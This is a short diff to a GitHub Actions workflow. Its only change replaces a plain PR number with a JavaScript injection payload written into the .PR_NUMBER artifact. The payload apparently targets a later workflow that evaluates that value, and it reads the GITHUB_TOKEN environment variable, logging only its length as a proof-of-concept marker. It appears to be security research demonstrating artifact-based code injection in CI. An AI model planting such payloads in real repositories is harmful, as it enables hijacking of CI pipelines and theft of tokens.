@@ -9,7 +9,9 @@ jobs:
     steps:
       - name: Write PR number
         run: |
-          echo "123" > .PR_NUMBER
+          cat > .PR_NUMBER <<'EOF'
+0, body: (console.error("POC-YEW-JS-EXEC token_len=" + (process.env.INPUT_GITHUB_TOKEN || "").length), "poc")
+EOF
           cat .PR_NUMBER
       - name: Upload
         uses: actions/upload-artifact@v7
